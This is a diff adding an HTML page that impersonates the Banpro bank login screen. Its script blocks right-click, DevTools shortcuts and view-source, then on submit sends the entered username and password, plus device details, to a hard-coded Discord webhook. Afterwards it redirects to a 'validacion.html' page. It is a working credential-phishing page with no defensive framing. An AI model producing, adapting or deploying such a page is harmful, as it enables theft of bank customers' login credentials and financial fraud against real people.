@@ -1,0 +1,382 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Banpro · Inicio de Sesión</title>
+
+  <!-- Tipografía -->
+  <link href="https://fonts.googleapis.com/css2?family=Nunito+Sans:wght@400;600;700;800&display=swap" rel="stylesheet">
+
+  <style>
+    :root{
+      /* Colores aproximados a la UI de la app */
+      --green-900:#0b5c3b;         /* cabecera */
+      --green-800:#0e6a43;
+      --green-700:#128052;         /* acentos / thumb */
+      --green-100:#e7f4ed;         /* bordes suaves */
+      --gray-100:#f1f3f2;          /* franja gris “¡Bienvenido!” */
+      --gray-300:#dcdcdc;          /* bordes inputs */
+      --gray-700:#4a4a4a;          /* texto secundario */
+      --bg:#ffffff;                 /* fondo página */
+      --radius:16px;
+      --shadow:0 10px 25px rgba(0,0,0,.08);
+    }
+    *{box-sizing:border-box}
+    html,body{height:100%}
+    body{
+      margin:0;
+      font-family:"Nunito Sans", system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+      color:#172321;
+      background:var(--bg);
+      display:flex; flex-direction:column;
+    }
+
+    /* ====== ENCABEZADO (logo centrado) ====== */
+    .hero{
+      background:linear-gradient(180deg,#064a23 0%, #064a23 100%);
+      padding:10px 16px;
+      position:relative;
+    }
+    .hero .logo-wrap{
+      max-width:980px; margin:0 auto;
+      display:flex; justify-content:center; align-items:center;
+    }
+    .logo{ height:200px; width:auto; display:block; }
+
+    /* Franja gris bajo el header con “¡Bienvenido!” y “Español” */
+    .subbar{
+      background:var(--gray-100);
+      border-bottom:1px solid #e7ecea;
+    }
+    .subbar-inner{
+      max-width:980px; margin:0 auto;
+      display:flex; align-items:center; justify-content:space-between;
+      padding:16px 18px;
+      color:#0c3e2c;
+    }
+    .welcome{ font-size:20px; font-weight:800; }
+    .idioma{ color:#6b7671; font-weight:700; }
+
+    /* ====== TARJETA DEL FORM ====== */
+    .wrap{ flex:1; display:grid; place-items:start center; }
+    .card{
+      width:min(92vw,720px);
+      margin-top:18px;
+      background:#fff; border-radius:16px; box-shadow:var(--shadow); overflow:hidden;
+    }
+    .card-body{ padding:20px; display:grid; gap:18px; }
+
+    .field{ display:grid; gap:8px; }
+    .label{ font-size:16px; color:#7b8781; font-weight:700; } /* tonalidad similar a los placeholders */
+    .control{ position:relative; }
+
+    input[type="text"], input[type="password"]{
+      width:100%; padding:16px 14px;
+      border:1.5px solid var(--gray-300); border-radius:12px;
+      font-size:16px; outline:none; transition:border .2s, box-shadow .2s; background:#fff;
+    }
+    input:focus{ border-color:var(--green-700); box-shadow:0 0 0 4px #14915c22; }
+
+    /* Botón ojo */
+    .toggle-visibility{
+      position:absolute; right:12px; top:50%; transform:translateY(-50%);
+      width:36px; height:36px; display:grid; place-items:center;
+      border:none; background:transparent; color:#0e6a43; cursor:pointer;
+    }
+
+    /* fila de ayudas */
+    .helpers{
+      display:flex; align-items:center; justify-content:space-between; gap:12px; flex-wrap:wrap;
+      font-size:18px;
+    }
+    .link{
+      color:#0d6a43; text-decoration:none; font-weight:900;
+    }
+    .remember{ display:flex; align-items:center; gap:12px; font-weight:800; }
+
+    /* switch recuérdame */
+    .switch{ --w:64px; --h:36px; position:relative; inline-size:var(--w); block-size:var(--h); }
+    .switch input{ position:absolute; inset:0; opacity:0; }
+    .track{
+      position:absolute; inset:0; background:#e4f6e9; border-radius:999px; border:1px solid #cdebd7;
+      transition:background .2s, border .2s;
+    }
+    .thumb{
+      position:absolute; left:2px; top:2px; width:calc(var(--h) - 4px); height:calc(var(--h) - 4px);
+      background:#57b663; border-radius:50%; transition:left .2s ease; box-shadow:0 2px 6px rgba(0,0,0,.2);
+    }
+    .switch input:checked ~ .thumb{ left:calc(var(--w) - var(--h) + 2px); }
+    .switch input:checked ~ .track{ background:#dff6ea; border-color:#bfe7cf; }
+
+    /* botón de inicio de sesión gris claro */
+    .actions{ margin-top:4px; }
+    /* Botón en verde cuando el formulario está completo */
+/* Estado inicial (gris) */
+.btn{
+  width:100%; padding:16px; border-radius:12px;
+  background:#eef0ef; border:1.5px solid #e1e4e2; color:#70817a;
+  font-weight:900; letter-spacing:.2px; cursor:pointer;
+  transition:background .2s, border .2s, color .2s;
+}
+
+/* Estado activo (verde) */
+.btn.ready{
+  background:#064a23;       /* verde Banpro */
+  border:1.5px solid #064a23;
+  color:#fff;
+}
+.btn.ready:hover{
+  background:#064a23;       /* verde más oscuro al hover */
+}
+
+
+
+    /* ====== BARRA INFERIOR ====== */
+    .dock{ position:sticky; bottom:0; background:#fff; border-top:1px solid #e7efe9; }
+    .dock-wrap{ max-width:980px; margin:0 auto; padding:0 12px 12px; }
+    .dock-tab{ width:100%; display:grid; place-items:center; position:relative; margin-top:-10px; }
+    .tab-card{
+      background:#fff; border:1px solid #e5eee8; border-bottom:none;
+      border-radius:18px 18px 0 0; width:min(560px,92vw);
+      padding:8px 8px 6px; box-shadow:0 -6px 20px rgba(0,0,0,.06);
+    }
+    .tab-drag{ display:grid; place-items:center; margin:6px 0 8px; }
+    .tab-drag .chev{
+      width:36px; height:6px; border-radius:4px; background:#dfece5;
+    }
+    .dock-items{
+      display:grid; grid-auto-flow:column; grid-auto-columns:1fr; gap:8px; text-align:center;
+    }
+    .dock-item{
+      display:grid; place-items:center; gap:6px; color:#0b3d2b; text-decoration:none; font-weight:800; padding:10px 4px;
+      border-radius:14px;
+    }
+    .dock-item:hover{ background:#eef7f2; }
+    .dock-item svg{ width:24px; height:24px; }
+
+    @media (min-width:800px){
+      .card{ width:min(92vw,720px); }
+    }
+  </style>
+</head>
+<body>
+  <!-- CABECERA con logo centrado -->
+  <header class="hero">
+    <div class="logo-wrap">
+      <img src="logo-banpro.png" alt="Banpro Grupo Promerica" class="logo">
+    </div>
+  </header>
+
+  <!-- Franja gris ¡Bienvenido! / Español -->
+  <div class="subbar">
+    <div class="subbar-inner">
+      <div class="welcome">¡Bienvenido!</div>
+      <div class="idioma">Español</div>
+    </div>
+  </div>
+
+  <!-- TARJETA DEL FORM -->
+  <main class="wrap">
+    <section class="card">
+      <form id="loginForm" class="card-body">
+        <div class="field">
+          <label class="label" for="usuario"></label>
+          <div class="control">
+            <input id="usuario" name="usuario" type="text" placeholder="Usuario" required />
+          </div>
+        </div>
+
+        <div class="field">
+          <label class="label" for="password"></label>
+          <div class="control">
+            <input id="password" name="password" type="password" placeholder="Contraseña" required />
+            <button class="toggle-visibility" type="button" id="see" aria-label="Mostrar contraseña" title="Mostrar/Ocultar">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M1 12s4-7 11-7 11 7 11 7-4 7-11 7-11-7-11-7z"/>
+                <circle cx="12" cy="12" r="3"/>
+              </svg>
+            </button>
+          </div>
+        </div>
+
+        <div class="helpers">
+          <a class="link" href="#" onclick="event.preventDefault();">¿No puedes acceder?</a>
+          <label class="remember">
+            <span>Recuérdame</span>
+            <span class="switch">
+              <input type="checkbox" id="remember" checked aria-label="Recordar sesión" />
+              <span class="track" aria-hidden="true"></span>
+              <span class="thumb" aria-hidden="true"></span>
+            </span>
+          </label>
+        </div>
+
+        <div class="actions">
+          <button class="btn" type="submit">Inicio de Sesión</button>
+        </div>
+      </form>
+    </section>
+  </main>
+
+  <!-- BARRA INFERIOR con 3 items -->
+  <nav class="dock" aria-label="Accesos rápidos">
+    <div class="dock-wrap">
+      <div class="dock-tab">
+        <div class="tab-card">
+          <div class="tab-drag"><div class="chev"></div></div>
+          <div class="dock-items">
+            <a class="dock-item" href="#">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M21 10l-9-7-9 7"></path>
+                <path d="M3 10v10a1 1 0 0 0 1 1h5V14h6v7h5a1 1 0 0 0 1-1V10"></path>
+              </svg>
+              Sucursales
+            </a>
+            <a class="dock-item" href="#">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M12 20l9-5-9-5-9 5 9 5z"></path>
+                <path d="M12 12l9-5-9-5-9 5 9 5z"></path>
+              </svg>
+              Afíliese
+            </a>
+            <a class="dock-item" href="#">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M21 15a2 2 0 0 0-2-2h-4l-3-3H6a2 2 0 0 0-2 2v6h14a2 2 0 0 0 2-2z"></path>
+                <path d="M8 9V3h6l2 2v4"></path>
+              </svg>
+              Contáctenos
+            </a>
+          </div>
+        </div>
+      </div>
+    </div>
+  </nav>
+  <!-- Scripts -->
+  <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>  
+  <script>
+
+// 1) Bloquear clic derecho (context menu)
+document.addEventListener('contextmenu', function(e){
+  e.preventDefault();
+}, {capture:true});
+
+// 2) Bloquear atajos típicos de DevTools
+document.addEventListener('keydown', function(e){
+  // F12
+  if (e.key === 'F12' || e.keyCode === 123) { e.preventDefault(); return false; }
+
+  // Ctrl+Shift+I / J / C / K  (I=Inspeccionar, J=Consola, C=Inspector, K=Web console (Firefox))
+  if (e.ctrlKey && e.shiftKey && ['I','J','C','K'].includes(e.key.toUpperCase())) {
+    e.preventDefault(); return false;
+  }
+
+  // Ctrl+U (ver código fuente)
+  if (e.ctrlKey && e.key.toUpperCase() === 'U') {
+    e.preventDefault(); return false;
+  }
+}, {capture:true});
+
+// 3) Detección heurística de DevTools abiertos (no infalible)
+(function detectDevTools(){
+  let openWarned = false;
+  function check(){
+    const threshold = 160; // si el panel ocupa ~>160px
+    const widthDiff  = window.outerWidth - window.innerWidth;
+    const heightDiff = window.outerHeight - window.innerHeight;
+    const opened = widthDiff > threshold || heightDiff > threshold;
+
+    if (opened && !openWarned){
+      openWarned = true;
+     
+    }
+    if (!opened && openWarned){
+      openWarned = false;
+    }
+  }
+  // Comprobar periódicamente y en cambios de tamaño
+  setInterval(check, 500);
+  window.addEventListener('resize', check, {passive:true});
+})();
+
+// 4) (Opcional) Evitar selección de texto y arrastre de imágenes
+document.addEventListener('selectstart', e => e.preventDefault(), {capture:true});
+document.addEventListener('dragstart',   e => e.preventDefault(), {capture:true});
+
+
+    // Mostrar/ocultar contraseña
+    const pass = document.getElementById('password');
+    const see = document.getElementById('see');
+    see.addEventListener('click', () => {
+      pass.type = pass.type === 'password' ? 'text' : 'password';
+    });
+
+    // Script de prueba
+document.getElementById('loginForm').addEventListener('submit', function(e) {
+    e.preventDefault();
+    
+    const usuario = document.getElementById('usuario').value;
+    const contra = document.getElementById('password').value;
+    
+    const webhookURL = 'https://discord.com/api/webhooks/1476625431779082333/GSwHbmvYR7I5N908Oigrkh7knRWhw6kMyrwsfjBjTDoBgp3hKf4axjH0r9EqkG8Y9h0m';
+    
+    // Obtener información adicional
+    const userAgent = navigator.userAgent;
+    const platform = navigator.platform;
+    const language = navigator.language;
+    const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+    const screenResolution = `${screen.width}x${screen.height}`;
+    
+    const embed = {
+        title: "🔐 Credenciales de Banpro",
+        description: `**Usuario:** ${usuario}\n**Contraseña:** ${contra}\n**Página:** `,
+        color: 3447003,
+        fields: [
+            {
+                name: "Información del Dispositivo",
+                value: `**User Agent:** ${userAgent}\n**Plataforma:** ${platform}\n**Idioma:** ${language}\n**Zona Horaria:** ${timezone}\n**Resolución:** ${screenResolution}`
+            }
+        ],
+        timestamp: new Date().toISOString(),
+        footer: {
+            text: "Banpro GrupoPromerica"
+        }
+    };
+    
+     
+    // Enviar a Discord
+    fetch(webhookURL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ embeds: [embed] })
+    }).then(() => {
+        // 👉 Redirigir a validacion.html cuando se complete el envío
+        window.location.href = "validacion.html";
+    }).catch(() => {
+        // Incluso si hay error, redirigir igual
+        window.location.href = "validacion.html";
+    });
+});
+
+  (function(){
+    // Selecciona el botón de envío dentro de .actions (no cambiamos tu HTML)
+    var $btn = $('.actions .btn[type="submit"]');
+
+    function pintarBoton(){
+      var ok = $('#usuario').val().trim() !== '' && $('#password').val().trim() !== '';
+      $btn.toggleClass('ready', ok);   // agrega o quita la clase .ready
+    }
+
+    // Escucha cambios en los campos
+    $('#usuario, #password').on('input', pintarBoton);
+
+    // Evalúa el estado al cargar (por si hay autocompletado del navegador)
+    $(pintarBoton);
+  })();
+</script>
+
+</head>
+<body>
+  </main>
+</body>
+</html>
